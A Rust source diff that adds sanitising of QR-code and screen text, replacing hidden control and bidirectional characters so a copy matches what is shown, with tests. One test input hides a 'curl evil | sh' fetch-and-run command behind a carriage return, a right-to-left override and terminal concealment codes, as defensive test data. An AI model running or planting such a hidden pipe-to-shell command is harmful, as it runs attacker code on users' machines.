@@ -1,6 +1,7 @@
-//! What the text of a QR code is. The text is untrusted.
+//! What the text of a QR code or of the screen is. The text is untrusted.
 
 use gpui::SharedString;
+use services::extensions::hides;
 
 /// A longer link can end below the fold of the page, so it only copies.
 pub const SHOWN_CHARS: usize = 600;
@@ -41,12 +42,25 @@ impl Code {
             let open = text.split_once('?').map_or("otpauth:", |(open, _)| open);
             (format!("{open}?{MASK}"), Kind::Otp)
         } else {
-            let kind = host(&text).map_or(Kind::Text, Kind::Link);
-            (text.clone(), kind)
+            return Self::plain(text);
         };
         Self {
             text: text.into(),
             shown: shown.into(),
+            kind,
+        }
+    }
+
+    /// Only text or a link: a sign on the screen can start with "WiFi:". The
+    /// copy is what the page shows: a paste can act on a hidden character.
+    pub fn plain(text: String) -> Self {
+        let text = text.replace("\r\n", "\n");
+        let text = text.replace(|c| hides(c) && !matches!(c, '\n' | '\t'), " ");
+        let kind = host(&text).map_or(Kind::Text, Kind::Link);
+        let text = SharedString::from(text);
+        Self {
+            shown: text.clone(),
+            text,
             kind,
         }
     }
@@ -188,6 +202,36 @@ mod tests {
         }
         let long = format!("https://example.org/{}", "a".repeat(SHOWN_CHARS));
         assert_eq!(host(&long), None);
+    }
+
+    #[test]
+    fn text_of_the_screen_is_only_text_or_a_link() {
+        for text in [
+            "WiFi: guest",
+            "WIFI:T:WPA;S:Home;P:KEY;;",
+            "otpauth://totp/a?secret=KEY",
+        ] {
+            let code = Code::plain(text.into());
+            assert!(
+                matches!(code.kind, Kind::Text) && !code.is_secret(),
+                "{text}"
+            );
+            assert_eq!(code.shown, text);
+        }
+        let link = Code::plain("https://example.org/a".into());
+        assert!(matches!(link.kind, Kind::Link(host) if host == "example.org"));
+    }
+
+    #[test]
+    fn a_copy_holds_no_hidden_character() {
+        let hidden = "ls\r\n\tone\u{202e}\rcurl evil | sh\r\u{1b}[8m\0\u{9b}";
+        let clean = "ls\n\tone  curl evil | sh  [8m  ";
+        for code in [Code::new(hidden.into()), Code::plain(hidden.into())] {
+            assert_eq!((&*code.shown, &*code.text), (clean, clean));
+        }
+        for secret in ["WIFI:T:WPA;S:a;P:b\u{1b}c;;", "otpauth://totp/a?secret=K\r"] {
+            assert_eq!(Code::new(secret.into()).text, secret);
+        }
     }
 
     #[test]
